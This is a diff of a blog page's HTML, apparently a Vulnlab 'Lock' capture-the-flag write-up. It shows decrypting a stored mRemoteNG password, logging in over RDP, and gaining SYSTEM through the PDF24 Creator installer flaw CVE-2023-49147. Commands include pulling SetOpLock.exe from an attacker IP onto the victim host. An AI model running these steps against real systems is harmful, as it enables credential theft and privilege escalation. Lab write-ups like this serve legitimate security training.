class="string">&quot;0&quot;</span> <span class="attr">VNCProxyUsername</span>=<span class="string">&quot;&quot;</span> <span class="attr">VNCProxyPassword</span>=<span class="string">&quot;&quot;</span> <span class="attr">VNCColors</span>=<span class="string">&quot;ColNormal&quot;</span> <span class="attr">VNCSmartSizeMode</span>=<span class="string">&quot;SmartSAspect&quot;</span> <span class="attr">VNCViewOnly</span>=<span class="string">&quot;false&quot;</span> <span class="attr">RDGatewayUsageMethod</span>=<span class="string">&quot;Never&quot;</span> <span class="attr">RDGatewayHostname</span>=<span class="string">&quot;&quot;</span> <span class="attr">RDGatewayUseConnectionCredentials</span>=<span class="string">&quot;Yes&quot;</span> <span class="attr">RDGatewayUsername</span>=<span class="string">&quot;&quot;</span> <span class="attr">RDGatewayPassword</span>=<span class="string">&quot;&quot;</span> <span class="attr">RDGatewayDomain</span>=<span class="string">&quot;&quot;</span> <span class="attr">InheritCacheBitmaps</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritColors</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritDescription</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritDisplayThemes</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritDisplayWallpaper</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritEnableFontSmoothing</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritEnableDesktopComposition</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritDomain</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritIcon</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritPanel</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritPassword</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritPort</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritProtocol</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritPuttySession</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRedirectDiskDrives</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRedirectKeys</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRedirectPorts</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRedirectPrinters</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRedirectSmartCards</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRedirectSound</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritSoundQuality</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritResolution</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritAutomaticResize</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritUseConsoleSession</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritUseCredSsp</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRenderingEngine</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritUsername</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritICAEncryptionStrength</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDPAuthenticationLevel</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDPMinutesToIdleTimeout</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDPAlertIdleTimeout</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritLoadBalanceInfo</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritPreExtApp</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritPostExtApp</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritMacAddress</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritUserField</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritExtApp</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCCompression</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCEncoding</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCAuthMode</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCProxyType</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCProxyIP</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCProxyPort</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCProxyUsername</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCProxyPassword</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCColors</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCSmartSizeMode</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritVNCViewOnly</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDGatewayUsageMethod</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDGatewayHostname</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDGatewayUseConnectionCredentials</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDGatewayUsername</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDGatewayPassword</span>=<span class="string">&quot;false&quot;</span> <span class="attr">InheritRDGatewayDomain</span>=<span class="string">&quot;false&quot;</span> /&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">mrng:Connections</span>&gt;</span></span><br></pre></td></tr></table></div></figure>
 <p>This is a <code class="nb">mRemoteNG</code> config file belonging to the <code class="nb">gale.dekarios</code> user. However, the password is encrypted. A quick google search for “mremoteng password decrypt” leads us to this tool <a target="_blank" rel="noopener" href="https://github.com/gquere/mRemoteNG_password_decrypt">https://github.com/gquere/mRemoteNG_password_decrypt</a> that decrypts mRemoteNG configuration files. Running it gives us the decrypted password:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>python3 mremoteng_decrypt.py config.xml</span><br><span class="line is-out">Name: RDP/Gale</span><br><span class="line is-out">Hostname: Lock</span><br><span class="line is-out">Username: Gale.Dekarios</span><br><span class="line is-out">Password: &lt;REDACTED&gt;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>python3 mremoteng_decrypt.py config.xml</span>
+Name: RDP/Gale
+Hostname: Lock
+Username: Gale.Dekarios
+Password: &lt;REDACTED&gt;</pre></div></figure>
 <p>Now that we have the password, we can try to RDP into the machine</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>xfreerdp /u:gale.dekarios /d:WORKGROUP /p:&#x27;&lt;REDACTED&gt;&#x27; /v:lock.vl /size:1280x720</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>xfreerdp /u:gale.dekarios /d:WORKGROUP /p:&#x27;&lt;REDACTED&gt;&#x27; /v:lock.vl /size:1280x720</span></pre></div></figure>
 <p>Indeed, we got an RDP session and can read the user flag :)</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">C:\\Users\\gale.dekarios&gt;cd Desktop</span><br><span class="line"></span><br><span class="line">C:\\Users\\gale.dekarios\\Desktop&gt;type user.txt</span><br><span class="line">VL&#123;REDACTED&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>C:\\Users\\gale.dekarios&gt;cd Desktop
+
+C:\\Users\\gale.dekarios\\Desktop&gt;type user.txt
+VL&#123;REDACTED&#125;</pre></div></figure>
 <h2 id="SYSTEM"><a href="#SYSTEM" class="headerlink" title="SYSTEM"></a>SYSTEM</h2><p>In <code class="nb">C:</code> drive, there is an interesting <code class="nb">_install</code> directory:</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">C:\\&gt;cmd /c dir /A</span><br><span class="line"> Volume in drive C has no label.</span><br><span class="line"> Volume Serial Number is A03D-9CEF</span><br><span class="line"></span><br><span class="line"> Directory of C:\\</span><br><span class="line"></span><br><span class="line">12/28/2023  06:17 AM    &lt;DIR&gt;          $Recycle.Bin</span><br><span class="line">12/27/2023  12:38 PM    &lt;DIR&gt;          $WinREAgent</span><br><span class="line">01/19/2024  04:56 AM    &lt;DIR&gt;          Config.Msi</span><br><span class="line">12/27/2023  06:14 PM    &lt;JUNCTION&gt;     Documents and Settings [C:\\Users]</span><br><span class="line">01/19/2024  04:36 AM            12,288 DumpStack.log.tmp</span><br><span class="line">12/27/2023  11:11 AM    &lt;DIR&gt;          Gitea</span><br><span class="line">12/27/2023  10:27 AM    &lt;DIR&gt;          inetpub</span><br><span class="line">01/19/2024  05:47 AM    &lt;DIR&gt;          Microsoft</span><br><span class="line">01/19/2024  04:36 AM     1,207,959,552 pagefile.sys</span><br><span class="line">05/08/2021  12:20 AM    &lt;DIR&gt;          PerfLogs</span><br><span class="line">12/28/2023  11:28 AM    &lt;DIR&gt;          Program Files</span><br><span class="line">12/28/2023  11:24 AM    &lt;DIR&gt;          Program Files (x86)</span><br><span class="line">12/28/2023  11:24 AM    &lt;DIR&gt;          ProgramData</span><br><span class="line">12/27/2023  06:14 PM    &lt;DIR&gt;          Recovery</span><br><span class="line">12/27/2023  06:14 PM    &lt;DIR&gt;          System Volume Information</span><br><span class="line">01/19/2024  04:39 AM    &lt;DIR&gt;          temp</span><br><span class="line">12/28/2023  06:14 AM    &lt;DIR&gt;          Users</span><br><span class="line">12/28/2023  11:18 AM    &lt;DIR&gt;          Windows</span><br><span class="line">12/28/2023  11:23 AM    &lt;DIR&gt;          _install</span><br><span class="line">               2 File(s)  1,207,971,840 bytes</span><br><span class="line">              17 Dir(s)   5,546,426,368 bytes free</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>C:\\&gt;cmd /c dir /A
+ Volume in drive C has no label.
+ Volume Serial Number is A03D-9CEF
+
+ Directory of C:\\
+
+12/28/2023  06:17 AM    &lt;DIR&gt;          $Recycle.Bin
+12/27/2023  12:38 PM    &lt;DIR&gt;          $WinREAgent
+01/19/2024  04:56 AM    &lt;DIR&gt;          Config.Msi
+12/27/2023  06:14 PM    &lt;JUNCTION&gt;     Documents and Settings [C:\\Users]
+01/19/2024  04:36 AM            12,288 DumpStack.log.tmp
+12/27/2023  11:11 AM    &lt;DIR&gt;          Gitea
+12/27/2023  10:27 AM    &lt;DIR&gt;          inetpub
+01/19/2024  05:47 AM    &lt;DIR&gt;          Microsoft
+01/19/2024  04:36 AM     1,207,959,552 pagefile.sys
+05/08/2021  12:20 AM    &lt;DIR&gt;          PerfLogs
+12/28/2023  11:28 AM    &lt;DIR&gt;          Program Files
+12/28/2023  11:24 AM    &lt;DIR&gt;          Program Files (x86)
+12/28/2023  11:24 AM    &lt;DIR&gt;          ProgramData
+12/27/2023  06:14 PM    &lt;DIR&gt;          Recovery
+12/27/2023  06:14 PM    &lt;DIR&gt;          System Volume Information
+01/19/2024  04:39 AM    &lt;DIR&gt;          temp
+12/28/2023  06:14 AM    &lt;DIR&gt;          Users
+12/28/2023  11:18 AM    &lt;DIR&gt;          Windows
+12/28/2023  11:23 AM    &lt;DIR&gt;          _install
+               2 File(s)  1,207,971,840 bytes
+              17 Dir(s)   5,546,426,368 bytes free</pre></div></figure>
 <p>It contains some software installer files:</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">C:\\&gt;cd _install</span><br><span class="line"></span><br><span class="line">C:\\_install&gt;dir</span><br><span class="line"> Volume in drive C has no label.</span><br><span class="line"> Volume Serial Number is A03D-9CEF</span><br><span class="line"></span><br><span class="line"> Directory of C:\\_install</span><br><span class="line"></span><br><span class="line">12/28/2023  11:21 AM        60,804,608 Firefox Setup 121.0.msi</span><br><span class="line">12/28/2023  05:39 AM        43,593,728 mRemoteNG-Installer-1.76.20.24615.msi</span><br><span class="line">12/14/2023  10:07 AM       462,602,240 pdf24-creator-11.15.1-x64.msi</span><br><span class="line">               3 File(s)    567,000,576 bytes</span><br><span class="line">               0 Dir(s)   5,546,401,792 bytes free</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>C:\\&gt;cd _install
+
+C:\\_install&gt;dir
+ Volume in drive C has no label.
+ Volume Serial Number is A03D-9CEF
+
+ Directory of C:\\_install
+
+12/28/2023  11:21 AM        60,804,608 Firefox Setup 121.0.msi
+12/28/2023  05:39 AM        43,593,728 mRemoteNG-Installer-1.76.20.24615.msi
+12/14/2023  10:07 AM       462,602,240 pdf24-creator-11.15.1-x64.msi
+               3 File(s)    567,000,576 bytes
+               0 Dir(s)   5,546,401,792 bytes free</pre></div></figure>
 <p>The <code>pdf24-creator-11.15.1-x64.msi</code> is intriguing. Googling “pdf24-creator-11.15.1 exploit” brings up a blogpost (<a target="_blank" rel="noopener" href="https://sec-consult.com/vulnerability-lab/advisory/local-privilege-escalation-via-msi-installer-in-pdf24-creator-geek-software-gmbh/">https://sec-consult.com/vulnerability-lab/advisory/local-privilege-escalation-via-msi-installer-in-pdf24-creator-geek-software-gmbh/</a>) about a privilege escalation vulnerability (CVE-2023-49147) with a proof-of-concept (PoC). Basically, we can run the following command to start the repair of <em>PDF24 Creator</em> and trigger the vulnerable actions without a UAC popup:</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">msiexec.exe /fa C:\\_install\\pdf24-creator-11.15.1-x64.msi</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>msiexec.exe /fa C:\\_install\\pdf24-creator-11.15.1-x64.msi</pre></div></figure>
 <p>The installer should start. Now, we need to set an oplock on the <code class="nb">faxPrnInst.log</code> file as soon as it gets read. We can do that using the <code class="nb">SetOpLock.exe</code> tool from <a target="_blank" rel="noopener" href="https://github.com/googleprojectzero/symboliclink-testing-tools">https://github.com/googleprojectzero/symboliclink-testing-tools</a>. First let’s transfer it to the victim machine</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\\temp&gt; </span>iwr &lt;http://10.8.0.210/SetOpLock.exe&gt; -outfile SetOpLock.exe</span><br><span class="line is-cmd"><span class="m-prompt">PS C:\\temp&gt; </span>ls</span><br><span class="line is-out"></span><br><span class="line is-out">    Directory: C:\\temp</span><br><span class="line is-out"></span><br><span class="line is-out">Mode                 LastWriteTime         Length Name</span><br><span class="line is-out">----                 -------------         ------ ----</span><br><span class="line is-out">-a----         1/19/2024   6:06 AM         116224 SetOpLock.exe</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">PS C:\\temp&gt; </span>iwr &lt;http://10.8.0.210/SetOpLock.exe&gt; -outfile SetOpLock.exe</span>
+<span class="is-cmd"><span class="m-prompt">PS C:\\temp&gt; </span>ls</span>
+
+    Directory: C:\\temp
+
+Mode                 LastWriteTime         Length Name
+----                 -------------         ------ ----
+-a----         1/19/2024   6:06 AM         116224 SetOpLock.exe</pre></div></figure>
 <p>Then we execute it like this:</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">C:\\temp\\SetOpLock.exe &quot;C:\\Program Files\\PDF24\\faxPrnInst.log&quot; r</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>C:\\temp\\SetOpLock.exe &quot;C:\\Program Files\\PDF24\\faxPrnInst.log&quot; r</pre></div></figure>
 <p>As per the blogpost, if the opis set, the cmd window that opens when pdf24-PrinterInstall.exe is executed doesn’t close:</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">PS C:\\temp&gt; </span>C:\\temp\\SetOpLock.exe &quot;C:\\Program Files\\PDF24\\faxPrnInst.log&quot; r</span><br><span class="line is-out">OpLock triggered, hit ENTER to close oplock</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">PS C:\\temp&gt; </span>C:\\temp\\SetOpLock.exe &quot;C:\\Program Files\\PDF24\\faxPrnInst.log&quot; r</span>
+OpLock triggered, hit ENTER to close oplock</pre></div></figure>
 <p>At this point, we need to follow these steps to spawn a SYSTEM shell:</p>
 <ul>
 <li>right click on the top bar of the cmd window.</li>
@@ -233,137 +377,65 @@
 <li>type “cmd.exe” in the top bar and press Enter.</li>
 </ul>
 <p>If all the steps are executed successfully, we should get a SYSTEM shell:</p>
-<figure class="highlight plaintext"><div class="code-bar"><span class="code-lang">Text</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line">C:\\Windows&gt;whoami</span><br><span class="line">nt authority\\system</span><br><span class="line"></span><br><span class="line">C:\\Windows&gt;type C:\\Users\\Administrator\\Desktop\\root.txt</span><br><span class="line">VL&#123;REDACTED&#125;</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre>C:\\Windows&gt;whoami
+nt authority\\system
+
+C:\\Windows&gt;type C:\\Users\\Administrator\\Desktop\\root.txt
+VL&#123;REDACTED&#125;</pre></div></figure>
 <p>That concludes the box. I hope you learned something new 🐈</p>
 
-      </div>
-
-      <footer class="post-foot">
-        
-          <ul class="chips chips-lg"><li><a href="/tags/vulnlab/">#vulnlab</a></li><li><a href="/tags/windows/">#windows</a></li><li><a href="/tags/gitea/">#gitea</a></li><li><a href="/tags/ci-cd/">#ci/cd</a></li><li><a href="/tags/mremoteng/">#mremoteng</a></li><li><a href="/tags/pdf24/">#pdf24</a></li><li><a href="/tags/cve-2023-49147/">#cve-2023-49147</a></li></ul>
-        
-
-        
-
-        
-          <nav class="adjacent" aria-label="More posts">
-            
-            
-              <a class="adjacent-link" href="/Bamboo-Vulnlab/" rel="prev" style="--h: 195">
-                <span class="adjacent-dir"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="m12 19-7-7 7-7" /><path d="M19 12H5" /></svg> Older</span>
-                <span class="adjacent-title">Bamboo - Vulnlab</span>
-              </a>
-            
-            
-              <a class="adjacent-link is-next" href="/CrackMapExec-and-NetExec-Cheat-Sheet/" rel="next" style="--h: 268">
-                <span class="adjacent-dir">Newer <svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M5 12h14" /><path d="m12 5 7 7-7 7" /></svg></span>
-                <span class="adjacent-title">NetExec Cheatsheet</span>
-              </a>
-            
-          </nav>
-        
-
-        
-          <section class="related">
-            <h2 class="section-label">Keep reading</h2>
-            <div class="related-grid">
-              
-                <a class="related-card" href="/Escape-Vulnlab/" style="--h: 174">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/escape-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Escape - Vulnlab</span>
-                  <time datetime="2024-05-28T18:57:00.000Z">May 28, 2024</time>
-                </a>
-              
-                <a class="related-card" href="/Job-Vulnlab/" style="--h: 298">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/job-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Job - Vulnlab</span>
-                  <time datetime="2023-10-25T12:19:27.000Z">Oct 25, 2023</time>
-                </a>
-              
-                <a class="related-card" href="/Media-Vulnlab/" style="--h: 289">
-                  <span class="related-cover">
-
-
-  <img class="cover-img" src="/img/thumbnails/media-vulnlab-flat.svg" alt="" loading="lazy" decoding="async">
-
-</span>
-                  <span class="related-title">Media - Vulnlab</span>
-                  <time datetime="2023-10-19T18:08:57.000Z">Oct 19, 2023</time>
-                </a>
-              
-            </div>
-          </section>
-        
-
-        
-
-      </footer>
     </div>
 
-    
+    <footer class="post-foot">
       
-      <button class="toc-btn" type="button" data-toc-open aria-expanded="false" aria-controls="toc" aria-label="On this page"><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true" focusable="false"><path d="M8 5h13" /><path d="M13 12h8" /><path d="M13 19h8" /><path d="M3 10a2 2 0 0 0 2 2h3" /><path d="M3 5v12a2 2 0 0 0 2 2h3" /></svg></button>
-      <div class="toc-backdrop" data-toc-close></div>
-      <div class="post-side" id="toc" data-toc-panel>
-        <nav class="toc-box" data-toc aria-label="On this page">
-          <div class="toc-head">
